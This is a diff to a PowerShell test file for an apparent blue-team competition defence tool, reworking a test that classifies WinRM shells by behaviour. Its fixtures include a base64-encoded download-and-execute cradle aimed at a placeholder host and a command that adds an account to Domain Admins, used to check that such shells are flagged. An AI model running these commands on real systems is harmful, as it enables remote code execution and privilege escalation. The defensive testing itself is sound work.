@@ -230,19 +230,27 @@ T 'rotation stops (no reset) when the new password cannot be saved' {
     if ($global:BwResets.Count) { 'an account was reset without a saved password' } elseif (@($r.notAttempted).Count -ne 2) { "notAttempted $(@($r.notAttempted) -join ',')" } else { $true }
 }
 
-T 'WinRM shell from the scorer address is kept whatever the account (random credlist accounts)' {
+T 'WinRM shells are judged by behaviour: a quick plain check is kept, the scorer address or a scoring account does not protect a shell' {
     $m = New-TestModule -Dc
     Mock $m 'Get-BwScorerIps' { @('203.0.113.50') }
     $r = & $m {
         $c = Get-BwContext
-        $a = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; clientIp = '203.0.113.50' }
-        $b = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; detail = 'from 203.0.113.50, idle PT1S' }
-        $x = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; clientIp = '10.9.9.9' }
-        $y = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\svc-ccdc-scoring'; clientIp = '10.9.9.9' }
-        $refused = try { Invoke-BwResponse @{ op = 'logoff'; kind = 'WinRM'; id = 'X'; user = 'CCDC\kiosk3'; clientIp = '203.0.113.50' } | Out-Null; $false } catch { $_.Exception.Message -match 'Refusing' }
-        @($a, $b, $x, $y, $refused)
+        $enc = { param($t) [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($t)) }
+        $p = { param($id, $parent, $name, $cl) [pscustomobject]@{ ProcessId = $id; ParentProcessId = $parent; Name = $name; CommandLine = $cl } }
+        # Scorer-like: 4 seconds old, ran "hostname" through an encoded PowerShell child.
+        $q = @{ 100 = (& $p 100 4 'winrshost.exe' 'winrshost.exe'); 101 = (& $p 101 100 'powershell.exe' "powershell -EncodedCommand $(& $enc '$ProgressPreference = ''SilentlyContinue'';hostname')") }
+        $quick = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; clientIp = '10.9.9.9'; shell = [pscustomobject]@{ ShellRunTime = 'P0DT0H0M4S'; ProcessId = 100 }; procs = $q }
+        # Same address as the scorer and a configured scoring account, but open 25 minutes: not the scorer.
+        $long = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\svc-ccdc-scoring'; clientIp = '203.0.113.50'; shell = [pscustomobject]@{ ShellRunTime = 'P0DT0H25M0S'; ProcessId = 200 }; procs = @{} }
+        # Seconds old, scorer address, but it downloads and runs code: not the scorer.
+        $d = @{ 300 = (& $p 300 4 'winrshost.exe' 'winrshost.exe'); 301 = (& $p 301 300 'powershell.exe' "powershell -enc $(& $enc 'IEX (New-Object Net.WebClient).DownloadString(''http://x/a'')')") }
+        $dl = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; clientIp = '203.0.113.50'; shell = [pscustomobject]@{ ShellRunTime = 'P0DT0H0M6S'; ProcessId = 300 }; procs = $d }
+        # Seconds old but adds a Domain Admin: not the scorer.
+        $a = @{ 400 = (& $p 400 4 'winrshost.exe' 'winrshost.exe'); 401 = (& $p 401 400 'cmd.exe' 'cmd /c net group "Domain Admins" rt.evil /add /domain') }
+        $add = Test-BwScorerShell $c @{ kind = 'WinRM'; user = 'CCDC\kiosk3'; shell = [pscustomobject]@{ ShellRunTime = 'P0DT0H0M3S'; ProcessId = 400 }; procs = $a }
+        @($quick, $long, $dl, $add)
     }
-    if (!$r[0] -or !$r[1]) { 'scorer-address shell not kept' } elseif ($r[2]) { "unrelated shell kept: $($r[2])" } elseif (!$r[3]) { 'configured scoring account not kept' } elseif (!$r[4]) { 'live response closed the scorer shell' } else { $true }
+    if (!$r[0]) { 'quick plain scoring check not kept' } elseif ($r[1]) { "long-lived shell kept because of address/account: $($r[1])" } elseif ($r[2]) { "download cradle kept: $($r[2])" } elseif ($r[3]) { "admin-adding shell kept: $($r[3])" } else { $true }
 }
 
 T 'hook hunt: file verdicts give certainty (Microsoft-signed weak, script/missing/user-writable strong)' {
